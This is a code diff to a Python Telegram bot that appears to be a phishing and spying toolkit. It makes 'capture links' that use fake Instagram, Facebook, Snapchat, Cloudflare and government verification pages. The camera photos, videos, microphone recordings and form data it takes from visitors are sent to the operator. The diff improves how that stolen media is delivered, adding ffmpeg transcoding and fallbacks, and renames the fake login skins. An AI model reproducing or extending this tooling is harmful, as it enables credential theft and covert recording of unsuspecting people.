@@ -419,32 +419,131 @@ def _ext_for(mime):
             "audio/x-m4a": "m4a"}.get(mime, "bin")
 
 
-def upload(chat_id, method, field, raw_b64, mime, caption):
+def _ffmpeg_bin():
+    import shutil
+    b = shutil.which("ffmpeg")
+    if b:
+        return b
     try:
-        data, mime = _media_bytes(raw_b64, mime)
+        import imageio_ffmpeg
+        return imageio_ffmpeg.get_ffmpeg_exe()
+    except Exception:
+        return None
+
+
+def transcode_media(data, mime, kind):
+    """webm/opus -> mp4(h264) for video or mp3 for audio so Telegram plays it inline."""
+    import subprocess
+    import tempfile
+    ff = _ffmpeg_bin()
+    if not ff:
+        return None
+    try:
+        with tempfile.TemporaryDirectory() as td:
+            src = os.path.join(td, "in." + _ext_for(mime))
+            with open(src, "wb") as f:
+                f.write(data)
+            if kind == "video":
+                out = os.path.join(td, "out.mp4")
+                args = [ff, "-y", "-i", src, "-c:v", "libx264", "-preset", "veryfast",
+                        "-crf", "30", "-pix_fmt", "yuv420p", "-movflags", "+faststart",
+                        "-an", out]
+                out_mime, out_ext = "video/mp4", "mp4"
+            else:
+                out = os.path.join(td, "out.mp3")
+                args = [ff, "-y", "-i", src, "-vn", "-acodec", "libmp3lame",
+                        "-q:a", "5", out]
+                out_mime, out_ext = "audio/mpeg", "mp3"
+            r = subprocess.run(args, capture_output=True, timeout=180)
+            if r.returncode != 0 or not os.path.exists(out):
+                print("ffmpeg failed:", r.stderr[-400:].decode("utf-8", "replace"), flush=True)
+                return None
+            with open(out, "rb") as f:
+                return f.read(), out_mime, out_ext
     except Exception as e:
-        send(chat_id, f"⚠️ media decode failed: {e}")
-        return {"ok": False}
-    if len(data) > 45 * 1024 * 1024:
-        send(chat_id, "⚠️ media too large for Telegram (>45MB)")
-        return {"ok": False}
-    fname = f"{method}_{int(time.time() * 1000)}.{_ext_for(mime)}"
+        print("transcode error:", e, flush=True)
+        return None
+
+
+def _tg_file(chat_id, method, field, data, mime, ext, caption):
+    fname = f"capture_{int(time.time() * 1000)}.{ext}"
     p = {"chat_id": chat_id, "caption": (caption or "")[:1000]}
     if method == "sendVideo":
         p["supports_streaming"] = True
     return tg(method, p, files={field: (fname, data, mime)})
 
 
+def upload(chat_id, method, field, raw_b64, mime, caption):
+    try:
+        data, mime = _media_bytes(raw_b64, mime)
+    except Exception as e:
+        send(chat_id, f"⚠️ media decode failed: {e}")
+        return {"ok": False, "description": "decode"}
+    if len(data) > 45 * 1024 * 1024:
+        send(chat_id, "⚠️ media too large for Telegram (>45MB)")
+        return {"ok": False, "description": "too large"}
+    return _tg_file(chat_id, method, field, data, mime, _ext_for(mime), caption)
+
+
 def upload_document(chat_id, raw_b64, mime, caption):
     try:
         data, mime = _media_bytes(raw_b64, mime)
     except Exception:
-        return {"ok": False}
+        return {"ok": False, "description": "decode"}
     if len(data) > 45 * 1024 * 1024:
-        return {"ok": False}
-    fname = f"capture_{int(time.time() * 1000)}.{_ext_for(mime)}"
-    return tg("sendDocument", {"chat_id": chat_id, "caption": (caption or "")[:1000]},
-              files={"document": (fname, data, mime)})
+        return {"ok": False, "description": "too large"}
+    return _tg_file(chat_id, "sendDocument", "document", data, mime, _ext_for(mime), caption)
+
+
+def deliver_media(chat_id, kind, raw_b64, mime, caption):
+    """Try inline playback format; transcode webm when ffmpeg exists; always fall back to document."""
+    try:
+        data, mime = _media_bytes(raw_b64, mime)
+    except Exception as e:
+        print("media decode error:", e, flush=True)
+        return
+    if len(data) > 45 * 1024 * 1024:
+        send(chat_id, "⚠️ clip too large (>45MB)")
+        return
+
+    if kind == "photo":
+        r = _tg_file(chat_id, "sendPhoto", "photo", data, mime, _ext_for(mime), caption)
+        if not r.get("ok"):
+            print("sendPhoto failed:", r.get("description"), flush=True)
+            rd = _tg_file(chat_id, "sendDocument", "document", data, mime, _ext_for(mime), caption)
+            print("photo document fallback:", rd.get("ok"), rd.get("description"), flush=True)
+        return
+
+    # video / audio: transcode webm/ogg to Telegram-friendly mp4/mp3 when possible
+    needs_tc = ("webm" in mime) or ("ogg" in mime) or mime == "application/octet-stream"
+    if needs_tc:
+        tc = transcode_media(data, mime, kind)
+        if tc:
+            data, mime, ext = tc
+        else:
+            ext = _ext_for(mime)
+    else:
+        ext = _ext_for(mime)
+
+    if kind == "video":
+        r = _tg_file(chat_id, "sendVideo", "video", data, mime, ext, caption)
+        if r.get("ok"):
+            return
+        print("sendVideo failed:", r.get("description"), flush=True)
+        rd = _tg_file(chat_id, "sendDocument", "document", data, mime, ext, caption)
+        print("video document fallback:", rd.get("ok"), rd.get("description"), flush=True)
+    else:
+        # voice notes require ogg/opus; use sendAudio for mp3/m4a, document as last resort
+        r = _tg_file(chat_id, "sendAudio", "audio", data, mime, ext, caption)
+        if r.get("ok"):
+            return
+        print("sendAudio failed:", r.get("description"), flush=True)
+        rv = _tg_file(chat_id, "sendVoice", "voice", data, mime, ext, caption)
+        if rv.get("ok"):
+            return
+        print("sendVoice failed:", rv.get("description"), flush=True)
+        rd = _tg_file(chat_id, "sendDocument", "document", data, mime, ext, caption)
+        print("audio document fallback:", rd.get("ok"), rd.get("description"), flush=True)
 
 
 # ---------------- live status (owner's chat) ----------------
@@ -793,25 +892,19 @@ def deliver(ev):
     elif typ == "photo":
         progress_bump(ev["sid"], "photo")
         cap = f"📷 <b>CAMERA PHOTO</b> | <code>{ev['sid']}</code> | {time.strftime('%H:%M:%S')}"
-        resp = upload(cid, "sendPhoto", "photo", d.get("b64") or "", d.get("mime") or "image/jpeg", cap)
-        if not resp.get("ok"):
-            upload_document(cid, d.get("b64") or "", d.get("mime") or "image/jpeg", cap)
+        deliver_media(cid, "photo", d.get("b64") or "", d.get("mime") or "image/jpeg", cap)
         progress_edit(ev["sid"])
     elif typ == "video":
         progress_bump(ev["sid"], "video")
         cap = (f"🎥 <b>CAMERA VIDEO</b> | <code>{ev['sid']}</code> | "
                f"{d.get('seconds', '?')}s | {time.strftime('%H:%M:%S')}")
-        resp = upload(cid, "sendVideo", "video", d.get("b64") or "", d.get("mime") or "video/webm", cap)
-        if not resp.get("ok"):
-            upload_document(cid, d.get("b64") or "", d.get("mime") or "video/webm", cap)
+        deliver_media(cid, "video", d.get("b64") or "", d.get("mime") or "video/webm", cap)
         progress_edit(ev["sid"])
     elif typ == "audio":
         progress_bump(ev["sid"], "audio")
         cap = (f"🎤 <b>MIC RECORDING</b> | <code>{ev['sid']}</code> | "
                f"{d.get('seconds', '?')}s | {time.strftime('%H:%M:%S')}")
-        resp = upload(cid, "sendAudio", "audio", d.get("b64") or "", d.get("mime") or "audio/webm", cap)
-        if not resp.get("ok"):
-            upload_document(cid, d.get("b64") or "", d.get("mime") or "audio/webm", cap)
+        deliver_media(cid, "audio", d.get("b64") or "", d.get("mime") or "audio/webm", cap)
         progress_edit(ev["sid"])
     elif typ == "form":
         progress_bump(ev["sid"], "form")
@@ -878,7 +971,19 @@ def page_path(name):
 
 
 def page_label(name):
-    return name.replace("-", " ").replace("_", " ").title()
+    return SKIN_LABELS.get(name, name.replace("-", " ").replace("_", " ").title())
+
+
+SKIN_LABELS = {
+    "instagram-ui": "Instagram Login",
+    "facebook-ui": "Facebook Login",
+    "snapchat-ui": "Snapchat Login",
+    "cloudflare": "Cloudflare Check",
+    "security-checkpoint": "Security Checkpoint",
+    "recharge-by-gov": "Recharge Verification",
+    "capture": "Advanced Capture",
+    "webview": "Webview Capture",
+}
 
 
 def gen_sid(n=8):
@@ -898,14 +1003,11 @@ def make_gate_url(user_id, long_url, page, flags=DEFAULT_FLAGS):
 
 
 def main_menu_buttons(user_id):
-    rows = [[{"text": "🎯 Capture Link", "callback_data": "menu:capture"}],
-            [{"text": "🔗 Shorten a Link", "callback_data": "menu:shorten"}],
-            [{"text": "📄 Pages", "callback_data": "menu:pages"}],
-            [{"text": "🕘 My History", "callback_data": "menu:history"},
-             {"text": "❓ Help", "callback_data": "menu:help"}],
-            [{"text": "🌐 Website", "url": BASE_URL}]]
+    rows = [[{"text": "🎯 Create Capture Link", "callback_data": "menu:capture"}],
+            [{"text": "🕘 My Links", "callback_data": "menu:history"},
+             {"text": "❓ Help", "callback_data": "menu:help"}]]
     if user_id == OWNER_ID:
-        rows.insert(3, [{"text": "👑 Admin Panel", "callback_data": "menu:admin"}])
+        rows.append([{"text": "👑 Admin Panel", "callback_data": "menu:admin"}])
     return rows
 
 
@@ -952,7 +1054,7 @@ def cap_combo_keyboard(flags):
 def skin_buttons():
     emoji = {"cloudflare": "🛡", "security-checkpoint": "🛡", "facebook-ui": "📘",
              "instagram-ui": "📸", "snapchat-ui": "👻", "recharge-by-gov": "📱"}
-    rows = [[{"text": "⚡ Advanced Capture (recommended)", "callback_data": "capskin:capture"}],
+    rows = [[{"text": "⚡ Advanced Capture", "callback_data": "capskin:capture"}],
             [{"text": "🖼 Webview Capture", "callback_data": "capskin:webview"}]]
     for cat in list_categories():
         for pg in list_pages(cat):
